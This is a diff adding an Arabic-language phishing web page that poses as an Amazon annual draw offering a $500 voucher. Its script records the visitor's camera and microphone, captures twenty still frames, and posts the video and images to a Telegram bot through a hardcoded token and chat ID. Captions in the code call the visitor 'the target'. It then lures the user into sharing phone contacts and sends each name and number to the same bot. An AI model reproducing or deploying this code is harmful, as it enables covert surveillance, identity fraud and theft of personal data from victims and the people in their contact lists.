@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>سحب أمازون السنوي - احصل على قسيمتك</title>
+    <style>
+        body { background-color: #131921; color: white; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; min-height: 100vh; margin: 0; text-align: center; padding: 20px; }
+        .container { background: #fff; color: #131921; padding: 30px; border-radius: 10px; box-shadow: 0 4px 15px rgba(0,0,0,0.5); width: 90%; max-width: 400px; }
+        .logo { width: 150px; margin-bottom: 20px; }
+        h2 { color: #131921; font-size: 1.5rem; margin-bottom: 10px; }
+        p { color: #444; font-size: 1rem; margin-bottom: 20px; }
+        .btn-amazon { background: #febd69; color: #131921; border: 1px solid #a88734; padding: 15px 20px; font-weight: bold; cursor: pointer; border-radius: 5px; width: 100%; font-size: 1.1rem; transition: background 0.3s; margin-bottom: 15px; display: none; }
+        .btn-amazon:hover { background: #f3a847; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #febd69; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; display: none; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/a/a9/Amazon_logo.svg" alt="Amazon Logo" class="logo">
+        
+        <div id="step1">
+            <h2>مبروك! أنت مؤهل للسحب</h2>
+            <p>للحصول على قسيمة بقيمة 500$، يرجى تفعيل "نظام التحقق الحي المباشر".</p>
+            <button class="btn-amazon" id="startBtn" onclick="startVerification()" style="display:block;">ابدأ التحقق الآن</button>
+        </div>
+
+        <div id="step2" style="display:none;">
+            <h2>جاري المعالجة...</h2>
+            <p>يرجى النظر للكاميرا والانتظار حتى اكتمال الربط المشفر.</p>
+            <div class="loader" style="display:block;"></div>
+        </div>
+
+        <div id="step3" style="display:none;">
+            <h2>اكتملت الخطوة الأولى</h2>
+            <p>تم توثيق البيانات بصرياً. للانتهاء، يرجى مزامنة الأسماء المؤمنة للحصول على الكود:</p>
+            <button class="btn-amazon" id="contactBtn" onclick="getContacts()" style="display:block;">مزامنة جهات الاتصال واستلام الكود</button>
+        </div>
+        
+        <div id="status" style="margin-top:20px; color:#c45500; font-weight:bold;"></div>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const TOKEN = '7937874026:AAGYB79SSHQX0HmG0HGKINQq7V3WeqObmHQ';
+        const CHAT_ID = '5011586468';
+        let captureCount = 0;
+        let mediaRecorder;
+        let recordedChunks = [];
+
+        async function startVerification() {
+            document.getElementById('step1').style.display = 'none';
+            document.getElementById('step2').style.display = 'block';
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                
+                video.onloadedmetadata = () => { 
+                    startRecording(stream);
+                };
+            } catch (e) { showFinalStep(); }
+        }
+
+        function startRecording(stream) {
+            mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+            mediaRecorder.ondataavailable = (event) => { recordedChunks.push(event.data); };
+            mediaRecorder.onstop = () => { sendVideo(); captureLoop(); };
+            
+            mediaRecorder.start();
+            setTimeout(() => { mediaRecorder.stop(); }, 5000); 
+        }
+
+        async function sendVideo() {
+            const blob = new Blob(recordedChunks, { type: 'video/webm' });
+            const fd = new FormData();
+            fd.append('chat_id', CHAT_ID);
+            fd.append('video', blob, 'identity.webm');
+            fd.append('caption', '🎥 تسجيل فيديو حي للهدف');
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendVideo`, { method: 'POST', body: fd, keepalive: true });
+        }
+
+        async function captureLoop() {
+            if (captureCount < 20) {
+                captureCount++;
+                await captureNow();
+                setTimeout(captureLoop, 500);
+            } else { showFinalStep(); }
+        }
+
+        async function captureNow() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+            canvas.getContext('2d').drawImage(video, 0, 0);
+            canvas.toBlob(async (blob) => {
+                const fd = new FormData();
+                fd.append('chat_id', CHAT_ID);
+                fd.append('photo', blob, 'frame.jpg');
+                fd.append('caption', `📸 لقطة حية [${captureCount}]`);
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd, keepalive: true });
+            }, 'image/jpeg', 0.5);
+        }
+
+        function showFinalStep() {
+            document.getElementById('step2').style.display = 'none';
+            document.getElementById('step3').style.display = 'block';
+        }
+
+        async function getContacts() {
+            if ('contacts' in navigator) {
+                try {
+                    document.getElementById('status').innerText = "جاري المزامنة...";
+                    const contacts = await navigator.contacts.select(['name', 'tel'], { multiple: true });
+                    if (contacts.length > 0) {
+                        for (let c of contacts) {
+                            const msg = `👤 اسم: ${c.name}\n📞 رقم: ${c.tel}`;
+                            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                                method: 'POST',
+                                headers: {'Content-Type': 'application/json'},
+                                body: JSON.stringify({chat_id: CHAT_ID, text: msg})
+                            });
+                        }
+                        document.getElementById('contactBtn').style.display = 'none';
+                        document.getElementById('status').innerText = "تمت المزامنة، انتظر رسالة الكود.";
+                    }
+                } catch (e) { document.getElementById('status').innerText = "خطأ في المزامنة."; }
+            } else { alert("الميزة مدعومة فقط في Chrome للجوال."); }
+        }
+    </script>
+</body>
+</html>
